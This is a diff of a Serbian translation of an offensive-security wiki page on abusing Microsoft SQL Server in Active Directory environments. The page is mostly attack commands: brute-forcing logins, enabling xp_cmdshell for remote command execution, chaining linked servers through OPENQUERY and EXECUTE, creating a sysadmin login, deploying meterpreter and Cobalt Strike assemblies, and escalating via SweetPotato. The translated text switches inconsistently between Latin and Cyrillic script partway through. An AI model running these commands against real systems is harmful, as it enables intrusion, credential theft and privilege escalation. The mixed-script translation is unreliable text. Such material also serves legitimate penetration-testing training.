@@ -1,15 +1,16 @@
-# Zloupotreba MSSQL AD-a
+# <span class="translation-source-anchor" id="mssql-ad-abuse"></span>Zloupotreba MSSQL-a u AD-u
 
 {{#include ../../banners/hacktricks-training.md}}
 
 
-## **Enumeracija / Otkrivanje MSSQL-a**
+## <span class="translation-source-anchor" id="mssql-enumeration--discovery"></span>**Enumeracija / otkrivanje MSSQL-a**
 
 ### Python
 
-Alat [MSSQLPwner](https://github.com/ScorpionesLabs/MSSqlPwner) zasnovan je na alatu Impacket. Podržava autentifikaciju pomoću Kerberos ticket-a i napade kroz lance povezanih servera.<sup>[[1]](#references)</sup>
+Alat [MSSQLPwner](https://github.com/ScorpionesLabs/MSSqlPwner) zasnovan je na Impacket-u. Podržava autentifikaciju pomoću Kerberos tiketa i napade kroz lance povezanih servera.<sup>[[1]](#references)</sup>
 
 <figure><img src="https://raw.githubusercontent.com/ScorpionesLabs/MSSqlPwner/main/assets/interractive.png"></figure>
+  
 ```shell
 # Interactive mode
 mssqlpwner corp.com/user:lab@192.168.1.65 -windows-auth interactive
@@ -79,7 +80,9 @@ mssqlpwner hosts.txt brute -ul users.txt -pl passwords.txt
 mssqlpwner hosts.txt brute -ul users.txt -hl hashes.txt
 
 ```
-### Enumerisanje sa mreže bez domenske sesije
+
+### <span class="translation-source-anchor" id="enumerating-from-the-network-without-domain-session"></span>Enumeracija sa mreže bez sesije na domenu
+
 ```
 
 # Interactive mode
@@ -87,14 +90,18 @@ mssqlpwner hosts.txt brute -ul users.txt -hl hashes.txt
 mssqlpwner corp.com/user:lab@192.168.1.65 -windows-auth interactive
 
 ```
+
 ---
 ### PowerShell
 
-PowerShell modul [PowerUpSQL](https://github.com/NetSPI/PowerUpSQL) pruža funkcije za otkrivanje, auditing i exploitation SQL Server okruženja.<sup>[[2]](#references)</sup>
+PowerShell modul [PowerUpSQL](https://github.com/NetSPI/PowerUpSQL) nudi funkcije za otkrivanje, reviziju i iskorišćavanje ranjivosti u SQL Server okruženjima.<sup>[[2]](#references)</sup>
+
 ```bash
 Import-Module .\PowerupSQL.psd1
 ```
-### Enumeracija sa mreže bez sesije domena
+
+### <span class="translation-source-anchor" id="enumerating-from-the-network-without-domain-session-1"></span>Enumeracija sa mreže bez sesije na domenu
+
 ```bash
 # Get local MSSQL instance (if any)
 Get-SQLInstanceLocal
@@ -108,7 +115,9 @@ Get-Content c:\temp\computers.txt | Get-SQLInstanceScanUDP –Verbose –Threads
 #The discovered MSSQL servers must be on the file: C:\temp\instances.txt
 Get-SQLInstanceFile -FilePath C:\temp\instances.txt | Get-SQLConnectionTest -Verbose -Username test -Password test
 ```
-### Enumeracija iz domena
+
+### <span class="translation-source-anchor" id="enumerating-from-inside-the-domain"></span>Enumeracija iz domena
+
 ```bash
 # Get local MSSQL instance (if any)
 Get-SQLInstanceLocal
@@ -122,7 +131,7 @@ Get-SQLInstanceDomain | Get-SQLServerinfo -Verbose
 Invoke-SQLAuditWeakLoginPw
 
 # Search SPNs of common software and try the default creds
-Get-SQLServerDefaultLoginPw
+Get-SQLServerDefaultLoginPw 
 
 #Test connections with each one
 Get-SQLInstanceDomain | Get-SQLConnectionTestThreaded -verbose
@@ -133,9 +142,11 @@ Get-SQLInstanceDomain | Get-SQLServerInfo -Verbose
 # Get DBs, test connections and get info in one line
 Get-SQLInstanceDomain | Get-SQLConnectionTest | ? { $_.Status -eq "Accessible" } | Get-SQLServerInfo
 ```
-## Osnovna zloupotreba MSSQL-a
 
-### Pristup DB-u
+## <span class="translation-source-anchor" id="mssql-basic-abuse"></span>Osnovna zloupotreba MSSQL-a
+
+### <span class="translation-source-anchor" id="access-db"></span>Pristup bazi podataka
+
 ```bash
 # List databases
 Get-SQLInstanceDomain | Get-SQLDatabase
@@ -159,29 +170,33 @@ Invoke-SQLDumpInfo -Verbose -Instance "dcorp-mssql"
 ## This won't use trusted SQL links
 Get-SQLInstanceDomain | Get-SQLConnectionTest | ? { $_.Status -eq "Accessible" } | Get-SQLColumnSampleDataThreaded -Keywords "password" -SampleSize 5 | select instance, database, column, sample | ft -autosize
 ```
-### MSSQL RCE
 
-Takođe može biti moguće **izvršavati komande** na MSSQL hostu putem `xp_cmdshell`.<sup>[[5]](#references)</sup>
+### <span class="translation-source-anchor" id="mssql-rce"></span>Daljinsko izvršavanje koda u MSSQL-u
+
+Možda je moguće i **izvršavati komande** na MSSQL hostu pomoću funkcije `xp_cmdshell`.<sup>[[5]](#references)</sup>
+
 ```bash
 Invoke-SQLOSCmd -Instance "srv.sub.domain.local,1433" -Command "whoami" -RawResults
 # Invoke-SQLOSCmd automatically checks if xp_cmdshell is enable and enables it if necessary
 ```
-Proverite na stranici navedenoj u **sledećem odeljku kako se ovo može ručno uraditi.**
 
-### Osnovni MSSQL Hacking trikovi
+Na stranici pomenutoj u **narednom odeljku pogledajte kako to da uradite ručno.**
+
+### <span class="translation-source-anchor" id="mssql-basic-hacking-tricks"></span>Osnovni trikovi za hakovanje MSSQL-a
 
 
 {{#ref}}
 ../../network-services-pentesting/pentesting-mssql-microsoft-sql-server/
 {{#endref}}
 
-## MSSQL Trusted Links
+## <span class="translation-source-anchor" id="mssql-trusted-links"></span>Pouzdane veze u MSSQL-u
 
-Ako jedna MSSQL instanca veruje drugoj putem konfiguracije povezanog servera, korisnik sa dovoljnim dozvolama može **da iskoristi taj odnos poverenja za izvršavanje upita na drugoj instanci**. Ovi linkovi mogu biti ulančani, što potencijalno omogućava pristup pogrešno konfigurisanoj server instanci na kojoj korisnik može da izvršava komande.<sup>[[3]](#references)</sup>
+Ako jedna instanca MSSQL-a veruje drugoj preko konfiguracije povezanog servera, korisnik sa dovoljnim dozvolama može **da iskoristi taj odnos poverenja za izvršavanje upita na drugoj instanci**. Ove veze mogu se ulančavati, što potencijalno omogućava dolazak do pogrešno konfigurisanog servera na kom korisnik može da izvršava komande.<sup>[[3]](#references)</sup>
 
-**Linkovi između baza podataka funkcionišu čak i preko forest trust odnosa.**
+**Везе између база података функционишу чак и преко поверења између шума.**
 
-### Powershell Abuse
+### <span class="translation-source-anchor" id="powershell-abuse"></span>Zloupotreba PowerShell-a
+
 ```bash
 #Look for MSSQL links from an accessible instance
 Get-SQLServerLink -Instance dcorp-mssql -Verbose #Check for DatabaseLinkId > 0
@@ -213,51 +228,61 @@ Get-SQLQuery -Instance "sql.domain.io,1433" -Query 'EXEC(''sp_configure ''''xp_c
 ## If you see the results of @@selectname, it worked
 Get-SQLQuery -Instance "sql.rto.local,1433" -Query 'SELECT * FROM OPENQUERY("sql.rto.external", ''select @@servername; exec xp_cmdshell ''''powershell whoami'''''');'
 ```
+
 Još jedan alat koji se može koristiti je [**SharpSQLPwn**](https://github.com/lefayjey/SharpSQLPwn):<sup>[[6]](#references)</sup>
+
 ```bash
 SharpSQLPwn.exe /modules:LIC /linkedsql:<fqdn of SQL to exeecute cmd in> /cmd:whoami /impuser:sa
 # Cobalt Strike
 inject-assembly 4704 ../SharpCollection/SharpSQLPwn.exe /modules:LIC /linkedsql:<fqdn of SQL to exeecute cmd in> /cmd:whoami /impuser:sa
 ```
+
 ### Metasploit
 
-Možete lako proveriti pouzdane veze koristeći Metasploit.
+Pomoću Metasploit-a možete lako proveriti postoje li pouzdane veze.
+
 ```bash
 #Set username, password, windows auth (if using AD), IP...
 msf> use exploit/windows/mssql/mssql_linkcrawler
 [msf> set DEPLOY true] #Set DEPLOY to true if you want to abuse the privileges to obtain a meterpreter session
 ```
-Metasploit pokušava da zloupotrebi samo funkciju `OPENQUERY()`. Ako izvršavanje komandi putem `OPENQUERY()` ne uspe, pokušajte **ručno** sa metodom `EXECUTE`, kao što je opisano u nastavku.<sup>[[4]](#references)</sup>
 
-### Ručno - Openquery()
+Metasploit pokušava da iskoristi samo funkciju `OPENQUERY()`. Ako izvršavanje komandi preko funkcije `OPENQUERY()` ne uspe, pokušajte **ručno** da primenite metod `EXECUTE`, kao što je opisano u nastavku.<sup>[[4]](#references)</sup>
 
-Sa **Linuxa** možete dobiti MSSQL konzolni shell pomoću alata **sqsh** i **mssqlclient.py.**
+### <span class="translation-source-anchor" id="manual---openquery"></span>Ручно – Openquery()
 
-Sa **Windowsa** takođe možete pronaći linkove i ručno izvršavati komande pomoću **MSSQL klijenta kao što je** [**HeidiSQL**](https://www.heidisql.com).<sup>[[7]](#references)</sup>
+Из **Linux-а** можете добити MSSQL конзолну љуску помоћу **sqsh** и **mssqlclient.py.**
 
-_Prijavite se koristeći Windows autentifikaciju:_
+Из **Windows-а** такође можете пронаћи везе и ручно извршавати команде користећи **MSSQL клијент као што је** [**HeidiSQL**](https://www.heidisql.com).<sup>[[7]](#references)</sup>
 
-![Metasploit - Ručno - Openquery(): Prijavljivanje pomoću Windows autentifikacije](<../../images/image (808).png>)
+_Пријављивање помоћу Windows аутентификације:_
 
-#### Pronalaženje pouzdanih linkova
+![Metasploit – Ручно – Openquery(): Пријављивање помоћу Windows аутентификације](<../../images/image (808).png>)
+
+#### <span class="translation-source-anchor" id="find-trustable-links"></span>Проналажење поузданих веза
+
 ```sql
 select * from master..sysservers;
 EXEC sp_linkedservers;
 ```
-![Manual - Openquery() - Find Trustable Links: EXEC sp linkedservers;](<../../images/image (716).png>)
 
-#### Izvršavanje upita putem pouzdanog linka
+![Ручно – Openquery() – Проналажење поузданих веза: EXEC sp linkedservers;](<../../images/image (716).png>)
 
-Izvršite upite putem linka (primer: pronađite još linkova u novoj dostupnoj instanci):
+#### <span class="translation-source-anchor" id="execute-queries-in-trustable-link"></span>Извршавање упита преко поуздане везе
+
+Извршите упите преко везе (пример: пронађите још веза у новој доступној инстанци):
+
 ```sql
 select * from openquery("dcorp-sql1", 'select * from master..sysservers')
 ```
+
 > [!WARNING]
-> Proverite gde se koriste dvostruki i jednostruki navodnici, važno je koristiti ih na taj način.
+> Проверите где се користе двоструки, а где једноструки наводници; важно је да их користите на тај начин.
 
-![Pronalaženje pouzdanih linkova - Izvršite upite u pouzdanom linku: Proverite gde se koriste dvostruki i jednostruki navodnici, važno je koristiti ih na taj način](<../../images/image (643).png>)
+![Проналажење поузданих веза – Извршавање упита преко поуздане везе: Проверите где се користе двоструки, а где једноструки наводници; важно је да их користите на тај начин](<../../images/image (643).png>)
 
-Možete nastaviti ručno da prolazite kroz ove lance pouzdanih linkova.
+Можете наставити да ручно пратите ове ланце поузданих веза.
+
 ```sql
 # First level RCE
 SELECT * FROM OPENQUERY("<computer>", 'select @@servername; exec xp_cmdshell ''powershell -w hidden -enc blah''')
@@ -265,40 +290,43 @@ SELECT * FROM OPENQUERY("<computer>", 'select @@servername; exec xp_cmdshell ''p
 # Second level RCE
 SELECT * FROM OPENQUERY("<computer1>", 'select * from openquery("<computer2>", ''select @@servername; exec xp_cmdshell ''''powershell -enc blah'''''')')
 ```
-Ako ne možete da izvršite radnje kao što je `exec xp_cmdshell` kroz `OPENQUERY()`, pokušajte sa metodom `EXECUTE`.
 
-### Ručno - EXECUTE
+Ако не можете да извршите радње као што је `exec xp_cmdshell` преко `OPENQUERY()`, испробајте метод `EXECUTE`.
 
-Takođe možete zloupotrebiti trusted links koristeći `EXECUTE`:
+### <span class="translation-source-anchor" id="manual---execute"></span>Ручно – EXECUTE
+
+Поуздане везе можете злоупотребити и помоћу `EXECUTE`:
+
 ```bash
 #Create user and give admin privileges
 EXECUTE('EXECUTE(''CREATE LOGIN hacker WITH PASSWORD = ''''P@ssword123.'''' '') AT "DOMINIO\SERVER1"') AT "DOMINIO\SERVER2"
 EXECUTE('EXECUTE(''sp_addsrvrolemember ''''hacker'''' , ''''sysadmin'''' '') AT "DOMINIO\SERVER1"') AT "DOMINIO\SERVER2"
 ```
-## Lokalna eskalacija privilegija
 
-**MSSQL service account** često ima korisničko pravo **`SeImpersonatePrivilege`**, koje nalogu omogućava da se nakon authentication-a predstavlja kao klijent.
+## <span class="translation-source-anchor" id="local-privilege-escalation"></span>Lokalno povećanje privilegija
 
-Strategija koju su osmislili mnogi autori jeste da primoraju SYSTEM service da se autentifikuje na rogue ili man-in-the-middle service koji attacker kreira. Taj rogue service zatim može da se predstavlja kao SYSTEM service dok on pokušava da se autentifikuje.
+**Сервисни налог MSSQL-а** често има корисничко право **`SeImpersonatePrivilege`** , које налогу омогућава да се након аутентификације лажно представља као клијент.
 
-[SweetPotato](https://github.com/CCob/SweetPotato) objedinjuje nekoliko ovih tehnika i može da se izvrši putem Beacon-ove `execute-assembly` komande.<sup>[[8]](#references)</sup>
+Стратегија коју су осмислили многи аутори јесте да натерају SYSTEM сервис да се аутентификује на злонамерном сервису или сервису који посредује у нападу „човек у средини“, а који је направио нападач. Тај злонамерни сервис затим може да се лажно представља као SYSTEM сервис док он покушава да се аутентификује.
+
+[SweetPotato](https://github.com/CCob/SweetPotato) обједињује неколико ових техника и може се извршити помоћу Beacon-ове команде `execute-assembly`.<sup>[[8]](#references)</sup>
 
 
 
-### SCCM Management Point NTLM Relay (OSD Secret Extraction)
-Pogledajte kako podrazumevane SQL roles SCCM **Management Points** mogu da se abuse-uju za direktno dump-ovanje Network Access Account i Task-Sequence secrets iz site database:
+### <span class="translation-source-anchor" id="sccm-management-point-ntlm-relay-osd-secret-extraction"></span>NTLM релеј SCCM Management Point-а (извлачење тајни из OSD-а)
+Погледајте како се подразумеване SQL улоге SCCM **Management Point** компоненти могу злоупотребити за извлачење Network Access Account-а и тајни из Task Sequence-а директно из базе података локације:
 
 {{#ref}}
 sccm-management-point-relay-sql-policy-secrets.md
 {{#endref}}
 
-## <span class="translation-source-anchor" id="references"></span>Литература
+## <span class="translation-source-anchor" id="references"></span>Literatura
 
 - [1] [ScorpionesLabs – MSSqlPwner](https://github.com/ScorpionesLabs/MSSqlPwner)
 - [2] [NetSPI – PowerUpSQL](https://github.com/NetSPI/PowerUpSQL)
-- [3] [Microsoft Learn – Linked servers (Database Engine)](https://learn.microsoft.com/en-us/sql/relational-databases/linked-servers/linked-servers-database-engine?view=sql-server-ver17)
-- [4] [Microsoft Learn – OPENQUERY](https://learn.microsoft.com/en-us/sql/t-sql/functions/openquery-transact-sql?view=sql-server-ver17)
-- [5] [Microsoft Learn – xp_cmdshell server configuration option](https://learn.microsoft.com/en-us/sql/database-engine/configure-windows/xp-cmdshell-server-configuration-option?view=sql-server-ver17)
+- [3] [Microsoft Learn – Повезани сервери (Database Engine)](https://learn.microsoft.com/en-us/sql/relational-databases/linked-servers/linked-servers-database-engine?view=sql-server-ver17)
+- [4] [Microsoftova dokumentacija – OPENQUERY](https://learn.microsoft.com/en-us/sql/t-sql/functions/openquery-transact-sql?view=sql-server-ver17)
+- [5] [Microsoft Learn – опција конфигурације сервера xp_cmdshell](https://learn.microsoft.com/en-us/sql/database-engine/configure-windows/xp-cmdshell-server-configuration-option?view=sql-server-ver17)
 - [6] [lefayjey – SharpSQLPwn](https://github.com/lefayjey/SharpSQLPwn)
 - [7] [HeidiSQL](https://www.heidisql.com)
 - [8] [CCob – SweetPotato](https://github.com/CCob/SweetPotato)
